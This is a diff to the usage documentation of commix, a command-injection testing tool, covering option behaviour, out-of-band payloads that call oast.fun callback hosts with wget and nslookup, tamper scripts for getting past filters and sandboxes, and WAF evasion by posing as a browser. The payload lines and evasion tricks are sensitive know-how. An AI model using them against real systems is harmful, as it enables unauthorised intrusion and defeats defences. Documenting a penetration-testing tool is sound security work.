 f.close()
 ")|:
@@ -3838,6 +3938,13 @@ f.close()
 Option: `--os-cmd=COMMAND`
 
 This option instructs commix to execute a single operating system command on the target if a command injection vulnerability is confirmed. Rather than launching an interactive shell, it performs one-off command execution and displays the command output directly in the console. 
+
+On a `cmd.exe` target the command cannot carry a double quote. It is written into the `for /f`
+clause the output is read back through, and a quote of its own closes that clause rather than
+reaching the shell, so the command never runs - doubling it, escaping it with a caret and writing
+the clause in its backquoted form were each tried against a `cmd.exe` and none of them carries it.
+commix says so rather than reporting an empty answer. A single quote is carried perfectly well; a
+caret is not, cmd.exe reading it as its own escape character and dropping it.
 
 It can be useful for:
 - Quickly verifying exploitability of a suspected injection point.
@@ -4105,7 +4212,7 @@ Identified the following injection point(s) with a total of 12 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Out-of-band (HTTPS)
  * Type: Blind command injection
- * Payload: GQS;wget -qO- https://72a0aal1zqvb09mbbob0xc0yiu2p9ufiu.oast.fun/RFEDZI$((7577+9175))RFEDZI;
+ * Payload: 127.0.0.1;wget -qO- https://72a0aal1zqvb09mbbob0xc0yiu2p9ufiu.oast.fun/RFEDZI$((7577+9175))RFEDZI;
 ```
 
 ### Self-hosted out-of-band server
@@ -4153,7 +4260,7 @@ Identified the following injection point(s) with a total of 10 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Out-of-band (DNS)
  * Type: Blind command injection
- * Payload: NBF;nslookup 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;getent hosts 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;host 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;ping -c1 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;
+ * Payload: 127.0.0.1;nslookup 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;getent hosts 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;host 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;ping -c1 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;
 ```
 
 ```bash
@@ -4231,7 +4338,7 @@ Identified the following injection point(s) with a total of 12 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Out-of-band (HTTP)
  * Type: Blind command injection
- * Payload: KSC;wget -qO- http://lbx2zcnplgaulz70gn2n00kgc4pbox5do.oast.fun/LOSMHW$((8507+9551))LOSMHW;
+ * Payload: 127.0.0.1;wget -qO- http://lbx2zcnplgaulz70gn2n00kgc4pbox5do.oast.fun/LOSMHW$((8507+9551))LOSMHW;
 ```
 
 ### Out-of-band polling interval
@@ -4298,13 +4405,17 @@ whose answers it already knows. Give one of them where that reading is not enoug
 
 | Option | A true answer is one where |
 |--------|----------------------------|
-| `--string=STR` | the page contains `STR` |
-| `--not-string=STR` | the page does not contain `STR` |
-| `--regexp=RE` | the page matches `RE` |
+| `--string=STR` | the response contains `STR` |
+| `--not-string=STR` | the response does not contain `STR` |
+| `--regexp=RE` | the response matches `RE` |
 | `--code=N` | the response status is `N` |
 
 > [!NOTE]
 > - Only one of them at a time: each says what a true answer is, and two would disagree.
+> - The response is its headers as well as its body, so an answer the application carries in a
+>   `Set-Cookie`, a `Location` or any header of its own is as usable as one it renders.
+> - `--regexp` is matched without regard to case, and `^` and `$` read the lines of the response
+>   rather than the whole of it.
 > - Anchor a `--string` to where the result is printed rather than to its words alone. A page that
 >   explains itself carries those words in its prose as well, and a pattern matching those matches
 >   every response - including the ones that answered no.
@@ -4465,19 +4576,19 @@ Identified the following injection point(s) with a total of 63 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: OUX;echo KJEBPF$(echo KJEBPF)KJEBPF;
+ * Payload: 127.0.0.1;echo KJEBPF$(echo KJEBPF)KJEBPF;
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: OUX;UUP="$(echo FCVIEA)";if [ ${#UUP} -eq 6 ];then echo HGBNFJ;fi;
+ * Payload: 127.0.0.1;UUPM=$(echo FCVIEA);if [ ${#UUPM} -eq 6 ];then echo HGBNFJ;fi;
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: OUX;UUP=$(echo NKJHZU);UUP1=${#UUP};sleep $((5*(6==$UUP1)));
+ * Payload: 127.0.0.1;UUPM=$(echo NKJHZU);UUPM1=${#UUPM};sleep $((5*(6==$UUPM1)));
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: OUX;UUP=$(echo TJNWQH >/tmp/MMOFCF.txt);UUP1=$(cat /tmp/MMOFCF.txt);if [ 6 -eq ${#UUP1} ];then echo HGBNFJ;fi;
+ * Payload: 127.0.0.1;UUPM=$(echo TJNWQH >/tmp/MMOFCF.txt);UUPM1=$(cat /tmp/MMOFCF.txt);if [ 6 -eq ${#UUPM1} ];then echo HGBNFJ;fi;
 ```
 
 ### Confirm the time-based technique with a plain, uncomputed delay
@@ -4577,6 +4688,19 @@ actually reaches the shell, and is confirmed:
 [info] GET parameter 'count' appears to be injectable via results-based classic command injection technique.
 ```
 
+### Compare pages by their titles
+Switch: `--titles`
+
+This switch compares pages by their title and nothing else. A page can carry a counter, a session id
+and an advert and still be the same page, while its title is the one line naming what the target
+decided to render - so where everything around it moves on its own, the title is what a true answer
+and a false one can still be told apart by. A page with no title compares as nothing at all, which
+is why this is worth giving only where the titles are known to differ between the two branches.
+
+```bash
+python commix.py --url="http://TARGET/search.php?q=1" --technique=b --titles
+```
+
 ### Compare pages by their textual content
 Switch: `--text-only`
 
@@ -4602,7 +4726,7 @@ Identified the following injection point(s) with a total of 87 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: EQM;SHM="$(echo KJPGKM)";[ ${#SHM} -eq 6 ];
+ * Payload: 127.0.0.1;SHMQ=$(echo KJPGKM);[ ${#SHMQ} -eq 6 ];
 ```
 
 ### Retrieve the boolean-based page's length without its body
@@ -4612,6 +4736,16 @@ Past a minimum page size - settled once, from the page the boolean-based calibra
 
 > [!IMPORTANT]
 > - Compression is turned off for the duration of this one request - a compressed response's `Content-Length` names the size on the wire, not the size the calibration lengths were measured on, and the two would never compare to anything meaningful.
+> - There is no body to look inside, so this switch is dropped where one of
+>   [`--string`, `--not-string`, `--regexp`](https://github.com/commixproject/commix/wiki/Usage#say-what-a-true-answer-looks-like),
+>   [`--text-only`](https://github.com/commixproject/commix/wiki/Usage#compare-pages-by-their-textual-content) or
+>   [`--titles`](https://github.com/commixproject/commix/wiki/Usage#compare-pages-by-their-titles) is given as well,
+>   and commix says which one it was dropped for. Both were given to tell a true answer from a false
+>   one, and the one that can still be answered is the one kept.
+> - [`--code`](https://github.com/commixproject/commix/wiki/Usage#say-what-a-true-answer-looks-like)
+>   and [`--lengths`](https://github.com/commixproject/commix/wiki/Usage#compare-pages-by-their-content-length)
+>   combine with it as they are: a status code and a length are both read off the header this switch
+>   already fetches.
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/blind.php?addr=127.0.0.1" --technique=b --null-connection
@@ -4639,6 +4773,8 @@ This option limits how many boundary combinations may fail to write the output f
 
 Left unset, the limit is the number of combinations there are to try, capped at 50. A set of boundaries small enough to get through is therefore gone through in full first: the combination that answers is as likely to be the last of them as any other, and stopping one short of it makes a perfectly writable document root look unwritable.
 
+A value of less than one is refused on the command line: it would stop the search before its first turn, and what gets reported then is a document root that answered nothing rather than a limit that could never have been met.
+
 ```bash 
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --failed-tries=3 --technique=f
 ```
@@ -4663,7 +4799,7 @@ Identified the following injection point(s) with a total of 11 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: File-based
  * Type: Blind command injection
- * Payload: JFX;echo XORUEK >/var/www/html/XORUEK.txt;
+ * Payload: 127.0.0.1;echo XORUEK >/var/www/html/XORUEK.txt;
 ```
 
 Where none of the directories tried can be written to, that is when the limit matters: the sweep stops after this many failures and offers a temporary directory instead, rather than working through every remaining boundary first.
@@ -4683,7 +4819,7 @@ Resumed the following injection point(s) from stored session:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: WWJ;echo TCZNCP$((38+20))$(echo TCZNCP)TCZNCP;
+ * Payload: 127.0.0.1;echo TCZNCP$((38+20))$(echo TCZNCP)TCZNCP;
 ```
 
 ---
@@ -4798,12 +4934,13 @@ language.
 | `phphexname` | PHP code injection only | Runs the command through a PHP function named in hex ("\x73\x68\x65\x6c\x6c\x5f\x65\x78\x65\x63"). |
 | `phpnoletters` | PHP code injection only | Runs the payload with no ASCII letter in it, reaching PHP's own execution functions through a name built from octal escapes ("\143\141\154\154..."), for a filter that rejects any letter outright. |
 | `phpnosymbols` | PHP code injection only | Rewrites the three places a PHP eval-sink payload still carries a digit, a quote or a semicolon, for a target rejecting all three at once (along with '$' and '_', which the payload never needed in the first place). |
+| `phpregreplace` | PHP code injection only | Carries the payload through a replacement string, doubling the backslashes it is written with and writing a backslash in front of a dollar sign that stands before a digit, for a sink evaluated by `preg_replace()`'s `e` modifier - which fills in the backreferences the replacement is read as naming before it evaluates anything. |
 | `phpserverheaders` | PHP code injection only, not time-related | Moves the function and the command out of the payload and into HTTP headers it reads back through `$_SERVER`. |
 | `pybuiltinsescape` | Python code injection only | Reaches every bare builtin the payload calls - `__import__`, `open`, `len`, `ord`, `chr` and the rest - through the subclasses of `object`, for a sink evaluating Python with `{"__builtins__": {}}` rather than its real ones. |
 | `pyhexname` | Python code injection only | Runs the command through a Python module and function named in hex ("\x6f\x73", "\x70\x6f\x70\x65\x6e"). |
 | `basicobjectescape` | Ruby code injection only | Runs the whole payload with `Kernel` as `self` (`::Kernel.instance_eval{ ... }`), for a sink evaluating Ruby inside a `BasicObject` instance rather than a plain `eval()`. |
 | `jsvmescape` | JavaScript code injection only | Reaches the payload's own `require()` through the constructor chain (`this.constructor.constructor("return process")()`), for a sink evaluating inside a Node `vm` sandbox rather than a plain `eval()`. |
-| `nashornexec` | JavaScript code injection only | Rewrites the payload's own `require()` calls into a Java-interop shim, and its arrow function and `trimEnd()` into ECMAScript-5 equivalents, for a sink evaluating JavaScript through Java's Nashorn engine rather than Node. |
+| `nashornexec` | JavaScript code injection only | Rewrites the payload's own `require()` calls into a Java-interop shim, and its arrow function into an ECMAScript-5 equivalent, for a sink evaluating JavaScript through Java's Nashorn engine rather than Node. |
 | `luadebugescape` | Lua code injection only | Reaches the payload's own `os`/`io` calls through `debug.getregistry()._LOADED`, for a sink evaluating Lua with a restricted environment that leaves them out of it. |
 
 #### Quoting
@@ -4842,6 +4979,16 @@ Replace or remove the space character a signature expects between a command and 
 | `space2randomblank` | POSIX shell | Replaces every occurrence of the payload's own whitespace with one drawn independently from a small set of equivalents (a tab, `${IFS}`, `$IFS$9`), rather than the one substitute every other `space2*` script settles on for the whole payload. |
 | `space2vtab` | **Windows** | Replaces space character (' ') with vertical tab (%0b) in a given payload. |
 
+A substitute that is an expansion (`${IFS}`, `$IFS$9`) is a separator only once the shell has
+expanded it and split what it expanded, which is not what a shell does everywhere a space can
+stand. Beside a keyword (`if`, `then`, `fi` and the rest), which is settled off the word as it was
+written; after a command's own assignments, whose words are not split; in front of a digit, which
+`$IFS$9` is read together with as one longer and equally empty parameter; and inside a quoted
+literal, where it is the string's own text rather than the gap between two words. commix writes a
+tab in those places, or leaves the whitespace as it was, so the payload still parses as the one it
+was built to be. The substitutes that are a character of their own - a tab, a `+`, a `%20` - need
+none of this.
+
 #### Obfuscation
 
 Rewrite the command itself - its name, its path, the order its characters come in - so what a filter
@@ -4854,7 +5001,7 @@ reads no longer matches what it is looking for.
 | `cmd2wildcard` | POSIX shell | Replaces the paths in the user-supplied operating system command with wildcards (/[b]in/[c]at). |
 | `dashlesstest` | POSIX shell, not eval | Runs `test`'s numeric comparisons without a "-" of their own - equality as string comparison, ordering through `expr`, whichever side of the comparison holds the plain number - for a target that strips a bare "-" outright. |
 | `noletters` | POSIX shell, not eval | Rewrites a bare command name in a given payload as a filename glob of the same length (echo -> /???/????), resolved by the shell against '/bin' rather than typed as a word. Only reaches a target whose '/bin' holds exactly one file of that length; an ambiguous match is left as the glob and fails outright. |
-| `printf2echo` | POSIX shell, not eval, pipe separator only | Replaces the printf-based ASCII to Decimal `printf '%d' "'$char"` with `echo -n $char \| od -An -tuC \| xargs`. The two pipes cannot be written out of it, so it is written only where a pipe is the separator being proved - under any other one they would be operators of its own. `od` counts unsigned, so the arithmetic that brings a signed reading back into range goes out with the reading itself. The time-based and tempfile-based techniques' pipe branches read each byte with `od` directly, so this script changes nothing for them; it reaches only byte readings in boolean-based payloads that use the `printf '%d'` form under a pipe. |
+| `printf2echo` | POSIX shell, not eval | Prints with `echo` wherever a payload prints with `printf`, for a target that refuses `printf` by name, and reads a byte with `echo -n $char | od -An -tuC | xargs` instead of `printf '%d' "'$char"` where the pipe is the separator under test. `echo` reads backslashes as escapes on some shells and a leading `-n` as an option, so such outputs may come back changed. |
 | `randomcase` | any | Replaces each character in a user-supplied OS command's name with a random case, read back by `awk` where the shell cares which case it was given. Only the name, on either target - a fold over the arguments would lower their own letters with it. |
 | `rev` | POSIX shell | Reverses (characterwise) the user-supplied operating system commands in a given payload - read back by `awk` where the separator under test is a `;` or a newline, and by `rev` through a pipe where it is anything else. |
 | `slash2env` | POSIX shell, not eval | Replaces slashes (/) with environment variable value '${PATH%%u*}'. |
@@ -4916,11 +5063,11 @@ This option displays a list of tamper scripts included with commix. These script
 python commix.py --list-tampers
 ```
 
-**PoC:** the first few of the forty-six, each with what it does to a payload:
+**PoC:** the first few of the forty-seven, each with what it does to a payload:
 ```text
 [info] Listing available tamper scripts.
 * jsvmescape.py - Reaches the payload's own require() through the constructor chain, for a sink evaluating inside a Node 'vm' sandbox rather than a plain eval().
-* nashornexec.py - Rewrites the grammar's require() calls into a Java-interop shim, and its arrow function and trimEnd() into ECMAScript-5 equivalents, for a sink evaluating JavaScript through Java's Nashorn engine rather than Node.
+* nashornexec.py - Rewrites the grammar's require() calls into a Java-interop shim, and its arrow function into an ECMAScript-5 equivalent, for a sink evaluating JavaScript through Java's Nashorn engine rather than Node.
 * phpconcat.py - Runs the command through a PHP function named in concatenated pieces ('she'.'ll_e'.'xec').
 * phphexname.py - Runs the command through a PHP function named in hex ("\x73\x68\x65\x6c\x6c\x5f\x65\x78\x65\x63").
 ```
@@ -5006,9 +5153,13 @@ Switch: `--skip-waf`
 
 This option disables commix’s heuristic detection of Web Application Firewalls (WAF), or other security mechanisms. It is useful when such detection mechanisms introduce false positives, slow down the scan, or interfere with payload delivery. Disabling WAF/IPS detection can improve performance and reduce noise in known environments but may also prevent commix from adapting payloads to bypass security filters.
 
+Before any of that, the request stops naming commix: on consent the `User-Agent` becomes a browser's, drawn from the same list `--random-agent` reads, and the `Accept` and `Accept-Language` that go with it are sent in place of the catch-all `*/*` a scanner sends. A filter that reads the `User-Agent` has settled what to do with the request before anything it carries is looked at, so no amount of rewriting the payload is an answer to one. A header you set yourself is left as it stands.
+
 When protection *is* found, commix asks whether to try getting past it and, if allowed, turns on the evasion that suits the target: chunked transfer encoding when the request carries POST data, and a set of tamper scripts covering the whitespace, the command names, the character casing and the client address that the request appears to come from. The set is chosen for the identified operating system, and it is stored in the session, so a resumed scan replays whatever got through the first time. Providing `--tamper` yourself turns this off, since the choice of evasion is then yours.
 
 Should everything still be blocked, the evasion is stepped up to a heavier set - one that breaks up the command names differently and moves to another whitespace character - and the techniques are tried again with it. What was detected and what was turned on is written to the JSON report, when one is requested with `--report-json`, so a finding reached through evasion is not left looking like one against an unprotected target.
+
+A block does not have to arrive as a status code. A filter that answers in-band serves its own short page with a `200`, and the application below is never reached - which anything reading the code alone takes for an ordinary answer, leaving the run to go on sending payloads that were refused before the sink. Such a page is told apart by how little it resembles the one the same target answered an ordinary request with, and is reported as `It seems some kind of WAF/IPS is protecting the target, answering in-band.`
 
 Where the blocked response carries a recognizable signature, the product itself is named rather than spoken of in general terms - `'Cloudflare' is protecting the target.` instead of `It seems some kind of WAF/IPS is protecting the target.` The same name is appended to the "blocked IP", "browser verification" and "CAPTCHA" warnings when one of those is what actually answered. Recognized today: `Cloudflare`, `Akamai`, `Imperva Incapsula`, `F5 BIG-IP ASM`, `Sucuri`, `ModSecurity`, `FortiWeb`, `Citrix Application Firewall`, `Barracuda WAF`, `Wallarm` and `AWS WAF`.
 
